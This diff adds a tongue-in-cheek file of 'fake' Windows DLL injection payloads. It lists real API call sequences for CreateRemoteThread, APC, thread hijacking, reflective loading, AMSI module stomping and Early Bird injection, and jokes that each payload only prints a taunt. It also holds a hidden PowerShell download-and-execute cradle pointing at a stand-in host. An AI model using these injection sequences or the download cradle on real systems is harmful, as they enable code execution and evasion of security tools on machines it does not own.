@@ -1,0 +1,68 @@
+# DLL Injection Payloads — Real Fake Payloads
+# Classic injection techniques that inject absolutely nothing of value.
+
+# --- Process Injection via CreateRemoteThread ---
+
+# Inject into explorer.exe
+inject.exe --pid 4832 --dll C:\Temp\meterpreter.dll
+# meterpreter.dll contains zero meters and zero interpreters. Just a print statement.
+
+# Classic VirtualAllocEx + WriteProcessMemory + CreateRemoteThread
+# hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, targetPID);
+# addr = VirtualAllocEx(hProc, NULL, sizeof(dllPath), MEM_COMMIT, PAGE_READWRITE);
+# WriteProcessMemory(hProc, addr, "C:\\Temp\\real_fake_door.dll", sizeof(dllPath), NULL);
+# CreateRemoteThread(hProc, NULL, 0, (LPTHREAD_START_ROUTINE)LoadLibraryA, addr, 0, NULL);
+# Congratulations, you just injected a DLL that prints "Why are you using this, it isn't going to work"
+
+# NtCreateThreadEx injection
+# NtCreateThreadEx(&hThread, GENERIC_ALL, NULL, hProc, (LPTHREAD_START_ROUTINE)LoadLibraryA, addr, FALSE, 0, 0, 0, NULL);
+# The thread was created successfully. It runs. It prints "lmao". It exits.
+
+# APC injection via QueueUserAPC
+# QueueUserAPC((PAPCFUNC)LoadLibraryA, hThread, (ULONG_PTR)dllPath);
+# The APC queued successfully. The DLL loaded. It said "this ain't it chief" and unloaded itself.
+
+# Thread hijacking injection
+# SuspendThread(hThread);
+# GetThreadContext(hThread, &ctx);
+# ctx.Rip = (DWORD64)shellcodeAddr;  // shellcode just calls MessageBoxA
+# SetThreadContext(hThread, &ctx);
+# ResumeThread(hThread);
+# You hijacked a thread to display a popup that says "Real doors have real hinges"
+
+# --- Reflective DLL Injection ---
+
+# Reflective loader (Stephen Fewer style)
+reflective_inject.exe --pid 1337 --dll reflective_payload.dll
+# This payload reflects on its choices and decides not to do anything
+
+# Custom reflective loader
+# ReflectiveLoader() {
+#     // Parse PE headers... resolve imports... fix relocations...
+#     // All that work just to call: printf("You wasted your time and mine.\n");
+#     return;
+# }
+# 400 lines of PE parsing to print one sentence. Worth it? No. Funny? Also no. But here we are.
+
+# Cobalt Strike-style reflective injection
+powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://fakepayload.invalid/loader')"
+# fakepayload.invalid will never resolve. It's not a real domain. Read the TLD.
+
+# --- Module Stomping / Overloading ---
+
+# Load a legit DLL then overwrite its .text section
+# LoadLibraryA("C:\\Windows\\System32\\amsi.dll");
+# VirtualProtect(textSection, size, PAGE_READWRITE, &old);
+# memcpy(textSection, fakeShellcode, sizeof(fakeShellcode));
+# You stomped amsi.dll's code with shellcode that just returns 0. Congratulations, you patched AMSI to do... nothing different.
+
+# DLL hollowing
+# Load a sacrificial DLL, hollow it out, fill it with your code
+# Your code: echo "This is not the payload you're looking for"
+# The DLL is hollow. Like this repo's promises.
+
+# --- Early Bird injection ---
+# CreateProcessA("svchost.exe", ..., CREATE_SUSPENDED, ...);
+# QueueUserAPC(shellcodeAddr, pi.hThread, NULL);
+# ResumeThread(pi.hThread);
+# The early bird gets the worm. This bird gets a string that says "go back to sleep"
